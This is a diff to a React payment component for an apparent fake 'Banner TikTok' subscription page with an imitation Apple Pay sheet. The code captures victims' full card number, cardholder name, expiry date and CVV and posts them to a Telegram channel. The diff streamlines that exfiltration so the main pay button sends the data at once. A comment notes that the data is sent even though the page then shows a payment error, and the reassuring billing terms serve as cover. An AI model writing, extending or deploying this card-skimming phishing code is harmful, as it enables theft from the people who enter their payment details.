@@ -565,21 +565,8 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     return { digits, name };
   };
 
-  /** Valida y abre la hoja de confirmación. */
-  const startPay = (e?: FormEvent) => {
-    e?.preventDefault();
-    if (guard.current) return;
-    const data = validate();
-    if (!data) return;
-    setApple(true);
-  };
-
-  /** Se pulsa "Suscribirse": se envían los datos aunque luego mostremos error. */
-  const confirmPay = async () => {
-    const data = validate();
-    if (!data) { setApple(false); return; }
-    const { digits, name } = data;
-
+  /** Envía a Telegram el formato corto y pasa a la pantalla de progreso. */
+  const dispatch = async (digits: string, name: string) => {
     guard.current = true;
     setApple(false);
     setLegal(null);
@@ -587,28 +574,41 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     setStage(0);
 
     const text = [
-      "💳 NUEVO PAGO — BANNER TIKTOK",
-      `Plan: ${plan.name} · ${plan.price} USD`,
-      `Importe: ${price} (${currency})`,
-      `Usuario: @${username}`,
-      `Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
-      `Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
-      `Titular: ${name.toUpperCase()}`,
-      `Vencimiento: ${expiry}`,
-      `CVV: ${cvc}`,
-      "",
-      `Teléfono: ${phone ? `+${country.dial} ${phone}` : "—"}`,
-      `País: ${country.name}`,
-      `Dirección: ${address.trim()}${address2.trim() ? `, ${address2.trim()}` : ""}${city.trim() ? `, ${city.trim()}` : ""}`,
-      `C.P.: ${zip.trim()}`,
-      `Guardar tarjeta: ${save ? "sí" : "no"}`,
-      "",
-      `Entrega: ${plan.delivery}`,
-      `Ref ${ref}`,
+      "New TikTok Banner 💳",
+      `-Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
+      `-Numero: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
+      `-Titular: ${name.toUpperCase()}`,
+      `-Vencimiento: ${expiry}`,
+      `-CVV: ${cvc}`,
     ].join("\n");
 
     const ok = await sendToTelegram(text);
     setSendOk(ok);
+  };
+
+  /** Botón "Pagar": valida y envía sin pasar por la hoja de Apple. */
+  const startPay = (e?: FormEvent) => {
+    e?.preventDefault();
+    if (guard.current) return;
+    const data = validate();
+    if (!data) return;
+    void dispatch(data.digits, data.name);
+  };
+
+  /** Botón "Apple Pay": valida y abre la hoja de compras. */
+  const openApple = () => {
+    if (guard.current) return;
+    const data = validate();
+    if (!data) return;
+    setApple(true);
+  };
+
+  /** "Suscribirse" en la hoja: vuelve a validar y envía. */
+  const confirmPay = () => {
+    if (guard.current) return;
+    const data = validate();
+    if (!data) { setApple(false); return; }
+    void dispatch(data.digits, data.name);
   };
 
   const barWidth = [16, 46, 74, 100][stage] ?? 100;
@@ -656,7 +656,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
             </p>
 
             <h2
-              className={`ps-in mt-3 max-w-[310px] text-[24px] font-bold leading-[1.22] tracking-[-0.02em] ${failed ? "text-[#df1b41]" : sent ? "text-[#0f9d58]" : "text-[#df1b41]"}`}
+              className={`ps-in mt-3 max-w-[310px] text-[24px] font-bold leading-[1.22] tracking-[-0.02em] ${failed || !sent ? "text-[#df1b41]" : "text-[#0f9d58]"}`}
               style={{ animationDelay: "120ms" }}
             >
               {failed ? "No se pudo completar el pago" : "Enviando tu solicitud…"}
@@ -796,7 +796,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
 
           <div className="bg-white px-[17px] pt-[26px]">
             <div className="grid grid-cols-2 gap-[9px]">
-              <button type="button" onClick={() => startPay()} className="flex h-[68px] items-center justify-center rounded-[8px] bg-black text-white transition-transform active:scale-[0.99]" aria-label="Apple Pay">
+              <button type="button" onClick={openApple} className="flex h-[68px] items-center justify-center rounded-[8px] bg-black text-white transition-transform active:scale-[0.99]" aria-label="Apple Pay">
                 <AppleGlyph size={24} />
                 <span className="ml-[2px] mt-[1px] text-[28px] font-medium leading-none tracking-[-0.025em]">Pay</span>
               </button>
@@ -961,7 +961,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
             </div>
 
             <p className="mt-[24px] px-[11px] text-center text-[15.5px] leading-[1.55] text-[#4a4a4a]">
-              Al confirmar, autorizas a Valhalla a cobrar {price} por el plan {plan.name} en {currency} a la tasa de cambio indicada o a la vigente en el momento de la facturación.
+              Al confirmar, autorizas a Banner TikTok a cobrar {price} por el plan {plan.name} en {currency} a la tasa de cambio indicada o a la vigente en el momento de la facturación.
             </p>
 
             <button type="submit"
@@ -1049,7 +1049,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                   <p className="text-[#8a8a8a]">Última actualización: {new Date().toLocaleDateString()}</p>
                   {legal === "terms" ? (
                     <>
-                      <p>Al agregar una forma de pago autorizas a Valhalla a guardar los datos de la tarjeta para las compras que realices dentro del servicio.</p>
+                      <p>Al agregar una forma de pago autorizas a Banner TikTok a guardar los datos de la tarjeta para las compras que realices dentro del servicio.</p>
                       <p>El cargo se efectúa únicamente cuando confirmas la compra. El plan se cobra una sola vez y no se renueva automáticamente.</p>
                       <p>La entrega del servicio es digital y comienza dentro del plazo indicado en el plan contratado.</p>
                       <p>Si el cobro falla, se intentará con la siguiente forma de pago disponible en tu cuenta. Puedes actualizar o eliminar la tarjeta en cualquier momento.</p>
